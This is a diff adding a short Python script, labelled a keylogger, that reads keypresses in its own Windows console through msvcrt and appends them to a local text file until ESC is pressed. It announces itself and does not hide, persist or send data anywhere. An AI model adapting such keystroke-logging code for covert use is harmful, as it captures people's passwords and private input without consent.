@@ -1,0 +1,17 @@
+import msvcrt
+import time
+log_file = "simple_keylog.txt"
+print("Keylogger started (Press ESC to stop)...")
+with open(log_file, "a") as f:
+    while True:
+        if msvcrt.kbhit():
+            key = msvcrt.getch()
+            if key == b'\x1b':  # ESC key to stop
+                print("\nKeylogger stopped.")
+                break
+            try:
+                f.write(key.decode('utf-8'))
+            except UnicodeDecodeError:
+                f.write(f"[{key}]")
+            f.flush()  
+        time.sleep(0.01)  
